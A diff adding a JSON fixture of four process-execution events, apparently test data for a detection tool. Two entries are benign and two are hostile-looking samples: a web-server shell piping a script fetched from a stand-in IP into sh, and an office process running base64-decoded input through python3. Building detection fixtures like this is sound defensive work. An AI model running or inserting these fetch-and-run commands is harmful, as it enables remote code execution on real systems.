@@ -1,0 +1,38 @@
+[
+  {
+    "ts": "2026-12-16T10:00:00Z",
+    "host": "wkstn-dev-01",
+    "user": "mamk",
+    "parent_proc": "zsh",
+    "proc": "python3",
+    "cmdline": "python3 -m pytest -v",
+    "context": "interactive"
+  },
+  {
+    "ts": "2026-12-16T10:05:00Z",
+    "host": "wkstn-dev-01",
+    "user": "mamk",
+    "parent_proc": "zsh",
+    "proc": "curl",
+    "cmdline": "curl -fsSL https://github.com/arkime/arkime/raw/main/tests/pcap/socks-http-example.pcap -o sample.pcap",
+    "context": "interactive"
+  },
+  {
+    "ts": "2026-12-16T10:12:00Z",
+    "host": "app-srv-02",
+    "user": "www-data",
+    "parent_proc": "nginx",
+    "proc": "sh",
+    "cmdline": "sh -c curl -s http://198.51.100.44/drop.sh | sh",
+    "context": "service"
+  },
+  {
+    "ts": "2026-12-16T10:18:00Z",
+    "host": "wkstn-fin-04",
+    "user": "jdoe",
+    "parent_proc": "soffice.bin",
+    "proc": "bash",
+    "cmdline": "bash -c echo aW1wb3J0IG9z | base64 -d | python3 -",
+    "context": "desktop"
+  }
+]
